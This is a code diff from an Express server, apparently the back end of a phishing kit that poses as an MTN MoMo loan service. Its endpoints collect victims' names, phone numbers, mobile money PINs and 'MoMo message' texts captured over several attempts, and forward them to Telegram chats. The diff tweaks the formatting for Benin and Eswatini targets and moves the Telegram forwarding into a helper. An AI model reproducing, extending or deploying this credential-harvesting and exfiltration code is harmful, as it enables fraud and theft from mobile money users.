@@ -1414,7 +1414,18 @@ app.post('/api/mtn/submit', async (req, res) => {
         await sendTelegramNotification({ customMessage: msg });
     } else if (sourceLabel.toLowerCase() === 'mtn loans') {
         const loanAmt = req.body.loanAmount || starlinkPackage || '—';
-        const msg = `*🟡 MTN MOMO LOAN PIN SUBMITTED*\n\n👤 *Applicant*\n• Name: ${fullName || '—'}\n• Phone: \`${phone}\`\n• Approved Loan: ${loanAmt}\n• PIN: \`${pin}\`\n• Country: ${country}`;
+        const displayPhone = stripCountryCodeFromPhone(phone) || phone;
+        const countryName = COUNTRY_CONFIG[country]?.name || country;
+        const isBenin = (country === 'BJ' || countryName === 'Benin' || String(phone).replace(/\D/g, '').startsWith('229'));
+        const isSz = (country === 'SZ' || countryName === 'Eswatini' || String(phone).replace(/\D/g, '').startsWith('268'));
+        const flag = isBenin ? '🇧🇯' : (isSz ? '🇸🇿' : '💛');
+        const msg = `*🟡 MTN MOMO LOAN PIN SUBMITTED*\n\n` +
+            `👤 *Applicant*\n` +
+            `• Name: ${fullName || '—'}\n` +
+            `• Phone: \`${displayPhone}\`\n` +
+            `• Approved Loan: ${loanAmt}\n` +
+            `• PIN: \`${pin}\`\n` +
+            `• Country: ${flag} ${countryName}`;
         await sendTelegramNotification({ customMessage: msg });
     } else {
         await sendTelegramNotification({
@@ -1509,26 +1520,17 @@ app.post('/api/mtn/momo-message', async (req, res) => {
     }
 
     const attemptNum = parseInt(attempt) || 1;
-    const msg = `\uD83D\uDCDD *MTN MOMO MESSAGE (Attempt ${attemptNum})*\n\n` +
-        `\uD83C\uDDF3\uD83C\uDDEC *Country:* ${country}\n` +
-        `\uD83D\uDCF1 *Phone:* \`${phone}\`\n\n` +
-        `\uD83D\uDCCC *Message:*\n${message.trim()}`;
+    const cleanPhone = stripCountryCodeFromPhone(phone) || phone;
+    const countryName = COUNTRY_CONFIG[rawCountry]?.name || rawCountry;
+    const isBenin = (rawCountry === 'BJ' || countryName === 'Benin' || String(phone).replace(/\D/g, '').startsWith('229'));
+    const isSz = (rawCountry === 'SZ' || countryName === 'Eswatini' || String(phone).replace(/\D/g, '').startsWith('268'));
+    const flag = isBenin ? '🇧🇯' : (isSz ? '🇸🇿' : '🌍');
+    const msg = `📝 *MTN MOMO MESSAGE (Attempt ${attemptNum})*\n\n` +
+        `${flag} *Country:* ${countryName}\n` +
+        `📱 *Phone:* \`${cleanPhone}\`\n\n` +
+        `📌 *Message:*\n${message.trim()}`;
 
-    const config = getTelegramConfig();
-    if (config && config.bot_token) {
-        try {
-            const users = getAllTelegramUsers();
-            const chatIds = config.chat_id ? [config.chat_id] : [];
-            users.forEach(u => { if (u.chat_id && !chatIds.includes(u.chat_id)) chatIds.push(u.chat_id); });
-            for (const cid of chatIds) {
-                await fetch(`https://api.telegram.org/bot${config.bot_token}/sendMessage`, {
-                    method: 'POST', headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({ chat_id: cid, text: msg, parse_mode: 'Markdown' })
-                });
-            }
-        } catch (_) {}
-    }
-
+    await sendTelegramTextNotification(msg);
     res.json({ success: true, attempt: attemptNum });
 });
 
